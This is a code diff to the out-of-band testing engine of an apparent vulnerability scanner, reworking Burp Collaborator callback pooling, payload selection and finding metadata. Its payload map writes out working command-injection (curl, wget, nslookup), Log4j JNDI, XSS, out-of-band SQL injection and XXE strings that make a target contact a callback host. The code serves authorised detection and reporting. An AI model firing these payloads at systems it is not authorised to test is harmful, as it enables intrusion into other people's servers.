@@ -94,6 +94,7 @@ class OASTEngine:
         self.server_thread: Optional[threading.Thread] = None
         self.callback_log: List[Dict[str, Any]] = []
         self.active_nonces: Dict[str, Dict[str, Any]] = {}
+        self._target_collaborator_contexts: Dict[str, Dict[str, Any]] = {}
         self.is_running = False
 
         # Auto-detect and wire Burp Suite Pro Collaborator via Burp MCP
@@ -164,15 +165,28 @@ class OASTEngine:
         """
         Generate a unique nonce and full callback URL for a test probe.
         Prioritizes Burp Collaborator when available for internet-facing validation.
+        Pools base collaborator context per target host to avoid excessive RPC handshakes.
         Returns: (nonce, callback_url)
         """
         if self.use_collaborator and self.burp_mcp_client:
-            clean_custom = re.sub(r"[^a-zA-Z0-9]", "", f"{vuln_type[:6]}{param_name[:6]}")[:12] or None
-            ctx = self.burp_mcp_client.generate_collaborator_context(custom_data=clean_custom)
-            if ctx:
-                domain = ctx["domain"]
-                payload_id = ctx["payload_id"]
-                full_callback_url = f"http://{domain}"
+            parsed_tgt = urllib.parse.urlparse(target_url)
+            tgt_key = parsed_tgt.netloc or target_url
+            cached_ctx = self._target_collaborator_contexts.get(tgt_key)
+            if not cached_ctx or (time.time() - cached_ctx.get("created_at", 0) > 1800):
+                clean_custom = re.sub(r"[^a-zA-Z0-9]", "", f"{vuln_type[:4]}")[:6] or None
+                ctx = self.burp_mcp_client.generate_collaborator_context(custom_data=clean_custom)
+                if ctx:
+                    ctx["created_at"] = time.time()
+                    self._target_collaborator_contexts[tgt_key] = ctx
+                    cached_ctx = ctx
+
+            if cached_ctx:
+                base_domain = cached_ctx["domain"]
+                base_payload_id = cached_ctx["payload_id"]
+                p_nonce = "".join(random.choices(string.ascii_lowercase + string.digits, k=8))
+                subdomain = f"{p_nonce}.{base_domain}"
+                payload_id = f"{p_nonce}_{base_payload_id}"
+                full_callback_url = f"http://{subdomain}"
                 self.active_nonces[payload_id] = {
                     "target_url": target_url,
                     "param_name": param_name,
@@ -180,7 +194,9 @@ class OASTEngine:
                     "created_at": time.time(),
                     "full_callback_url": full_callback_url,
                     "payload_id": payload_id,
-                    "domain": domain,
+                    "param_nonce": p_nonce,
+                    "subdomain": subdomain,
+                    "domain": base_domain,
                     "is_collaborator": True,
                 }
                 return payload_id, full_callback_url
@@ -209,91 +225,45 @@ class OASTEngine:
         parsed = urllib.parse.urlparse(callback_url)
         host_port = parsed.netloc or callback_url.replace("http://", "").replace("https://", "").split("/")[0]
 
-        if vuln_type in ("ssrf", "blind_ssrf"):
-            return [
-                callback_url,
-                f"{callback_url}?ref=ssrf_audit",
-                f"http://{host_port}",
-                f"https://{host_port}",
-            ]
-        elif vuln_type in ("cmdi", "rce", "blind_rce"):
-            return [
-                f"; curl -s {callback_url} #",
-                f"| curl -s {callback_url} #",
-                f"& curl -s {callback_url} &",
-                f"; wget -qO- {callback_url} #",
-                f"| wget -qO- {callback_url} #",
-                f"; nslookup {host_port} #",
-                f"||nslookup {host_port}||",
-            ]
-        elif vuln_type in ("log4j",):
-            return [
-                f"${{jndi:ldap://{host_port}/a}}",
-                f"${{jndi:rmi://{host_port}/a}}",
-                f"${{jndi:dns://{host_port}/a}}",
-            ]
-        elif vuln_type in ("xss", "blind_xss"):
-            return [
-                f"\"><script src=\"{callback_url}\"></script>",
-                f"\" autofocus onfocus=\"fetch('{callback_url}')\">",
-                f"<img src=\"{callback_url}\">",
-            ]
-        elif vuln_type in ("sqli", "blind_sqli"):
-            return [
-                f"'; SELECT LOAD_FILE(CONCAT('\\\\\\\\',{host_port},'\\\\a'));--",
-                f"'; EXEC master..xp_dirtree '//{host_port}/a';--",
-            ]
-        elif vuln_type in ("xxe", "blind_xxe"):
-            return [
-                f'<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % ext SYSTEM "{callback_url}"> %ext;]><root>&ext;</root>',
-                f'<!DOCTYPE test [<!ENTITY test SYSTEM "{callback_url}">]><test>&test;</test>',
-            ]
+        v_low = vuln_type.lower()
+        payload_map = {
+            "ssrf": [callback_url, f"{callback_url}?ref=ssrf_audit", f"http://{host_port}", f"https://{host_port}"],
+            "cmd": [f"; curl -s {callback_url} #", f"| curl -s {callback_url} #", f"& curl -s {callback_url} &", f"; wget -qO- {callback_url} #", f"| wget -qO- {callback_url} #", f"; nslookup {host_port} #", f"||nslookup {host_port}||"],
+            "rce": [f"; curl -s {callback_url} #", f"| curl -s {callback_url} #", f"& curl -s {callback_url} &", f"; wget -qO- {callback_url} #", f"| wget -qO- {callback_url} #", f"; nslookup {host_port} #", f"||nslookup {host_port}||"],
+            "log4j": [f"${{jndi:ldap://{host_port}/a}}", f"${{jndi:rmi://{host_port}/a}}", f"${{jndi:dns://{host_port}/a}}"],
+            "xss": [f"\"><script src=\"{callback_url}\"></script>", f"\" autofocus onfocus=\"fetch('{callback_url}')\">", f"<img src=\"{callback_url}\">"],
+            "sql": [f"'; SELECT LOAD_FILE(CONCAT('\\\\\\\\',{host_port},'\\\\a'));--", f"'; EXEC master..xp_dirtree '//{host_port}/a';--"],
+            "xxe": [f'<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % ext SYSTEM "{callback_url}"> %ext;]><root>&ext;</root>', f'<!DOCTYPE test [<!ENTITY test SYSTEM "{callback_url}">]><test>&test;</test>'],
+        }
+        for k, pl in payload_map.items():
+            if k in v_low:
+                return pl
         return [callback_url]
 
-    @staticmethod
-    def _get_vuln_metadata(vuln_type: str, param_name: str) -> Tuple[str, str, float, str, str, str, str]:
+    @classmethod
+    def _get_vuln_metadata(cls, vuln_type: str, param_name: str) -> Tuple[str, str, float, str, str, str, str]:
         v_low = vuln_type.lower()
-        if "ssrf" in v_low:
-            name = f"OWASP A10: Blind Server-Side Request Forgery (SSRF) on '{param_name}'"
-            sev = "HIGH"
-            cvss = 8.6
-            cve = "CWE-918"
-            desc = f"Target server triggered an out-of-band HTTP request to callback URL when injecting parameter '{param_name}'."
-            impact = "Server can be coerced into reaching internal microservices, cloud metadata services, or external unauthorized hosts."
-            rem = "Enforce strict destination allowlists and disable following arbitrary outbound URLs provided by clients."
-        elif "cmd" in v_low or "rce" in v_low or "log4j" in v_low:
-            name = f"OWASP A03: Blind OS Command Injection (RCE) on '{param_name}'"
-            sev = "CRITICAL"
-            cvss = 9.8
-            cve = "CWE-78"
-            desc = f"Target server executed injected system commands resulting in an out-of-band network callback via '{param_name}'."
-            impact = "Complete operating system compromise via unauthenticated remote code execution."
-            rem = "Never pass user-supplied input directly to system shells. Use parameterized process APIs."
-        elif "xss" in v_low:
-            name = f"OWASP A03: Blind Cross-Site Scripting (XSS) on '{param_name}'"
-            sev = "HIGH"
-            cvss = 7.5
-            cve = "CWE-79"
-            desc = f"Target application triggered an asynchronous browser request to callback URL via '{param_name}'."
-            impact = "Execution of arbitrary JavaScript in the context of administrative or victim user sessions."
-            rem = "Contextually encode all user-supplied data and implement Content Security Policy (CSP)."
-        elif "sql" in v_low:
-            name = f"OWASP A03: Out-Of-Band SQL Injection (OOB SQLi) on '{param_name}'"
-            sev = "CRITICAL"
-            cvss = 9.8
-            cve = "CWE-89"
-            desc = f"Target database executed out-of-band network interaction function via parameter '{param_name}'."
-            impact = "Complete backend database compromise and potential server access."
-            rem = "Use parameterized SQL statements and prepared queries."
-        else:
-            name = f"OWASP A05: Out-Of-Band XML External Entity Injection (XXE) on '{param_name}'"
-            sev = "HIGH"
-            cvss = 8.2
-            cve = "CWE-611"
-            desc = f"Target server parsed an external XML entity resulting in an out-of-band network callback via '{param_name}'."
-            impact = "Unauthorized external HTTP/DNS calls and potential internal file exfiltration."
-            rem = "Disable external DTD resolution and XML external entity processing in XML parsers."
-        return name, sev, cvss, cve, desc, impact, rem
+        meta_templates = {
+            "ssrf": ("OWASP A10: Blind Server-Side Request Forgery (SSRF)", "HIGH", 8.6, "CWE-918", "Target server triggered an out-of-band HTTP request to callback URL.", "Server can be coerced into reaching internal microservices, cloud metadata services, or external unauthorized hosts.", "Enforce strict destination allowlists and disable following arbitrary outbound URLs provided by clients."),
+            "cmd": ("OWASP A03: Blind OS Command Injection (RCE)", "CRITICAL", 9.8, "CWE-78", "Target server executed injected system commands resulting in an out-of-band network callback.", "Complete operating system compromise via unauthenticated remote code execution.", "Never pass user-supplied input directly to system shells. Use parameterized process APIs."),
+            "rce": ("OWASP A03: Blind OS Command Injection (RCE)", "CRITICAL", 9.8, "CWE-78", "Target server executed injected system commands resulting in an out-of-band network callback.", "Complete operating system compromise via unauthenticated remote code execution.", "Never pass user-supplied input directly to system shells. Use parameterized process APIs."),
+            "log4j": ("OWASP A03: Blind OS Command Injection (RCE)", "CRITICAL", 9.8, "CWE-78", "Target server executed injected system commands resulting in an out-of-band network callback.", "Complete operating system compromise via unauthenticated remote code execution.", "Never pass user-supplied input directly to system shells. Use parameterized process APIs."),
+            "xss": ("OWASP A03: Blind Cross-Site Scripting (XSS)", "HIGH", 7.5, "CWE-79", "Target application triggered an asynchronous browser request to callback URL.", "Execution of arbitrary JavaScript in the context of administrative or victim user sessions.", "Contextually encode all user-supplied data and implement Content Security Policy (CSP)."),
+            "sql": ("OWASP A03: Out-Of-Band SQL Injection (OOB SQLi)", "CRITICAL", 9.8, "CWE-89", "Target database executed out-of-band network interaction function.", "Complete backend database compromise and potential server access.", "Use parameterized SQL statements and prepared queries."),
+            "xxe": ("OWASP A05: Out-Of-Band XML External Entity Injection (XXE)", "HIGH", 8.2, "CWE-611", "Target server parsed an external XML entity resulting in an out-of-band network callback.", "Unauthorized external HTTP/DNS calls and potential internal file exfiltration.", "Disable external DTD resolution and XML external entity processing in XML parsers."),
+        }
+        for k, tpl in meta_templates.items():
+            if k in v_low:
+                tpl_name, sev, cvss, cve, desc_base, impact, rem = tpl
+                name = f"{tpl_name} on '{param_name}'"
+                desc = f"{desc_base} via '{param_name}'."
+                return name, sev, cvss, cve, desc, impact, rem
+
+        name = f"OWASP Insecure Interaction: Out-Of-Band Callback ({vuln_type.upper()}) on '{param_name}'"
+        desc = f"Target application executed an out-of-band network callback to verification listener via '{param_name}' under {vuln_type} testing."
+        impact = "Server triggers external network connections, indicating unconstrained request handling or injection."
+        rem = f"Validate and sanitize input on '{param_name}', and restrict outbound network access from backend application workers."
+        return name, "HIGH", 7.5, "CWE-918", desc, impact, rem
 
     def poll_callbacks(self, wait_seconds: float = 2.5) -> List[Dict[str, Any]]:
         """
@@ -357,14 +327,17 @@ class OASTEngine:
                     matched_interactions: Dict[str, List[Dict[str, Any]]] = {}
                     for ix in all_interactions:
                         ix_id = ix.get("id") or ix.get("payloadId") or ix.get("payload_id")
-                        ix_raw = str(ix)
+                        ix_raw = str(ix).lower()
                         matched = False
                         if ix_id and ix_id in collab_nonces:
                             matched_interactions.setdefault(ix_id, []).append(ix)
                             matched = True
                         if not matched:
                             for n_id, n_meta in collab_nonces.items():
-                                if (n_meta.get("domain") and n_meta["domain"] in ix_raw) or (n_id in ix_raw):
+                                p_nonce = (n_meta.get("param_nonce") or "").lower()
+                                sub = (n_meta.get("subdomain") or "").lower()
+                                dom = (n_meta.get("domain") or "").lower()
+                                if (p_nonce and p_nonce in ix_raw) or (sub and sub in ix_raw) or (dom and dom in ix_raw) or (n_id.lower() in ix_raw):
                                     matched_interactions.setdefault(n_id, []).append(ix)
                                     matched = True
                                     break
